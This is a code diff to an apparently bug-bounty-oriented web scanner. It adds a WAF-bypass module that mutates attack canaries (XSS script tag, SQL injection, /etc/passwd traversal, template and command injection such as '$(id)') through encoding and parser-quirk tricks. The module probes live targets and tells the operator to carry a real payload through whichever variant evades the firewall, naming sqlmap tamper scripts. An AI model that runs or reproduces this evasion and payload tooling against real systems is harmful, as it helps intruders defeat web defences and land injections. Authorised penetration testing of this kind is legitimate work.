@@ -293,7 +293,7 @@ except ImportError:
     console = _C()
 
 # ── Constants ─────────────────────────────────────────────────────────────────
-VERSION  = "5.6.1"
+VERSION  = "5.6.2"
 TIMEOUT  = 12
 UA = "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/128.0.0.0 Safari/537.36"
 BROWSER_HEADERS = {
@@ -4430,6 +4430,95 @@ def detect_nextjs_image_ssrf(base_url: str, oob: str = "", active: bool = False)
     return findings
 
 
+def waf_evade_mutations(payload: str) -> list:
+    """Deterministic WAF-evasion variants of a payload, ordered the way you'd try
+    them by hand: raw → case → encoding → parser-quirk → whitespace → null. Bounded
+    (~14) and deduped. Reused by the WAF-bypass prover and the evasive retry layer."""
+    out = []
+    def add(v):
+        if v and v not in out:
+            out.append(v)
+    add(payload)                                                    # raw baseline
+    add(payload.swapcase())
+    add("".join(c.upper() if i % 2 else c.lower() for i, c in enumerate(payload)))
+    add(quote(payload, safe=""))                                   # url-encode once
+    add(quote(quote(payload, safe=""), safe=""))                   # double url-encode
+    add(payload.replace("<", "%u003c").replace(">", "%u003e")
+               .replace("'", "%u0027").replace('"', "%u0022"))     # %uXXXX
+    add(payload.replace("<", "&#x3c;").replace(">", "&#x3e;"))     # html hex entity
+    if " " in payload:
+        add(payload.replace(" ", "/**/"))                          # SQL comment space
+        add(payload.replace(" ", "%09"))                           # tab
+        add(payload.replace(" ", "%0a"))                           # newline
+        add(payload.replace(" ", "+"))
+    if "../" in payload:
+        add(payload.replace("../", "..%2f"))
+        add(payload.replace("../", "....//"))                      # nested (strip-once bypass)
+        add(payload.replace("../", "%2e%2e%2f"))
+    add(payload + "%00")                                           # null byte
+    return out
+
+
+_WAF_CANARIES = [
+    ("xss",  "<script>alert(1)</script>"),
+    ("sqli", "' OR '1'='1' -- -"),
+    ("lfi",  "../../../../etc/passwd"),
+    ("ssti", "{{7*7}}"),
+    ("cmdi", ";id;"),
+    ("rce",  "$(id)"),
+]
+_WAF_BLOCK_STATUS = {403, 406, 429, 501, 999}
+
+
+def detect_waf_bypass(base_url: str) -> list:
+    """WAF rule-bypass prover — does for you what you do by hand in Burp.
+
+    For each attack-class canary, if the WAF BLOCKS the raw payload (challenge /
+    403-with-WAF-fingerprint), walk the evasion matrix and report the first
+    mutation that REACHES THE ORIGIN (no longer blocked). That mutation is the
+    encoding to carry your real payload through. Confirmed, low-FP: it only fires
+    when raw was blocked AND a mutation demonstrably got past the same rule.
+
+    Honest severity Low — a WAF bypass is an ENABLER, not a vuln on its own; the
+    reportable bug is whatever you then land through it. Gated behind --active.
+    """
+    findings = []
+    if not bool(HTTP_CFG.get("active")):
+        return findings
+    param = "q"
+    for cls, canary in _WAF_CANARIES:
+        raw_url = _raw_append(base_url, param, quote(canary, safe=""))
+        try:
+            bst, bh, bb = http_get(raw_url, follow=False, timeout=8)
+        except Exception:
+            continue
+        blocked, vendor = is_waf_challenge(bst, bh, bb)
+        if not blocked and bst not in _WAF_BLOCK_STATUS:
+            continue                                   # raw wasn't blocked → nothing to bypass here
+        for variant in waf_evade_mutations(canary)[1:]:
+            vurl = _raw_append(base_url, param, variant)
+            try:
+                vst, vh, vbody = http_get(vurl, follow=False, timeout=8)
+            except Exception:
+                continue
+            vblocked, _ = is_waf_challenge(vst, vh, vbody)
+            if vblocked or vst in _WAF_BLOCK_STATUS:
+                continue                               # still blocked → not a bypass
+            findings.append({
+                "severity": "Low",
+                "category": "waf-bypass",
+                "url": vurl,
+                "title": f"WAF rule bypass ({vendor or 'WAF'}, {cls}) — '{variant[:40]}' reaches the origin",
+                "evidence": (f"The {vendor or 'WAF'} blocks the raw {cls} canary (status {bst}) but passes the "
+                             f"mutation `{variant}` (status {vst}) straight to the origin. Use this encoding to "
+                             f"carry a real {cls} payload past the WAF — the bypass itself is only an enabler."),
+                "command": f'curl -si "{vurl}"   # not blocked, unlike the raw {cls} payload',
+                "remediation": "Normalise/decode input consistently at the edge and origin; don't rely on the WAF as the only control.",
+            })
+            break                                      # one working evasion per class is enough
+    return findings
+
+
 def _ver_tuple(v: str):
     return tuple(int(x) for x in v.split(".")[:3])
 
@@ -4535,6 +4624,7 @@ FRAMEWORK_MAP = {
     "mass-assignment":     ("T1190 Exploit Public-Facing App",  "A01:2021 Broken Access Control",   "WSTG-BUSL-03"),
     "oauth-redirect":      ("T1550 Use Alternate Auth Material","A01:2021 Broken Access Control",   "WSTG-ATHZ-04"),
     "aspnet":              ("T1190 Exploit Public-Facing App",  "A05:2021 Security Misconfig",      "WSTG-CONF-02"),
+    "waf-bypass":          ("T1562.001 Impair Defenses",        "A05:2021 Security Misconfig",      "WSTG-CONF-07"),
     "cve-feed":            ("T1595.002 Vulnerability Scanning", "A06:2021 Vulnerable Components",   "WSTG-INFO-09"),
 }
 
@@ -4649,6 +4739,14 @@ def exploitation_for(f: dict, domain: str) -> dict:
              "Walk every middleware-gated route you found (admin, dashboard, /api/* behind auth) with the header set.",
              "Impact proof = screenshot the protected page/data served WITHOUT a session, plus the decoy-header 403 "
              "side-by-side. Escalate severity to the sensitivity of what you reach (admin = Critical)."])
+
+    if cat == "waf-bypass":
+        return _exp("manual", "An ENABLER, not a standalone bug — the WAF rule is evadable, so now land a real "
+                              "payload through it. Do not submit the bypass alone; triagers reject it.",
+            [f'Confirm the evasion reaches origin: {f.get("command") or url}',
+             "Swap the canary for your actual payload in that SAME encoding (XSS → run the evasive dalfox set; "
+             "SQLi → sqlmap --tamper=charencode,space2comment; traversal → the nested/encoded form).",
+             "Report the vulnerability you LAND (XSS/SQLi/LFI/RCE); cite the WAF bypass as the delivery step."])
 
     if cat == "nosqli":
         return _exp("yes", "Authentication bypass / data exfiltration via MongoDB-style operator injection — "
@@ -6000,6 +6098,8 @@ def main():
                     help="Active OAuth redirect_uri validation-bypass test on discovered authorize endpoints")
     ap.add_argument("--aspnet",               action="store_true", dest="aspnet",
                     help="ASP.NET surface: trace.axd/elmah.axd exposure + __VIEWSTATE MAC-less lead")
+    ap.add_argument("--waf-bypass",           action="store_true", dest="waf_bypass",
+                    help="Prove which payload encodings slip past the WAF (case/encode/unicode/parser/space) (--active)")
     ap.add_argument("--tls-downgrade",        action="store_true", dest="tls_downgrade",
                     help="Flag https endpoints that 3xx-redirect to cleartext http://")
     ap.add_argument("--content",              action="store_true",
@@ -6094,6 +6194,7 @@ def main():
         args.manual = args.tools = args.deep = args.content = True
         args.access_bypass = args.tls_downgrade = True
         args.nextjs_bypass = args.nosqli_auth = args.mass_assign = args.oauth_test = args.aspnet = True
+        args.waf_bypass = True
         args.all_hosts = True
 
     # --full enables every module
@@ -6104,6 +6205,7 @@ def main():
         args.cve = args.idn = args.cache_poison = args.lib_versions = True
         args.access_bypass = args.tls_downgrade = args.xss = True
         args.nextjs_bypass = args.nosqli_auth = args.mass_assign = args.oauth_test = args.aspnet = True
+        args.waf_bypass = True
         args.manual = args.tools = args.deep = args.cve_feed = args.content = True
 
     # --deep needs the discovery modules to have something to test
@@ -6627,6 +6729,11 @@ def main():
         console.print("\n[bold]19c-iv. ASP.NET Surface[/bold]" if HAS_RICH else "\n19c-iv. ASP.NET Surface")
         for _h in cov_hosts[:4]:
             for af in detect_aspnet_surface(_h): all_findings.append(af)
+
+    if getattr(args, "waf_bypass", False):
+        console.print("\n[bold]19c-v. WAF Payload-Bypass Prover[/bold]" if HAS_RICH else "\n19c-v. WAF Bypass")
+        for _h in cov_hosts[:3]:
+            for wbf in detect_waf_bypass(_h): all_findings.append(wbf)
 
     # 20. S3
     if args.s3:
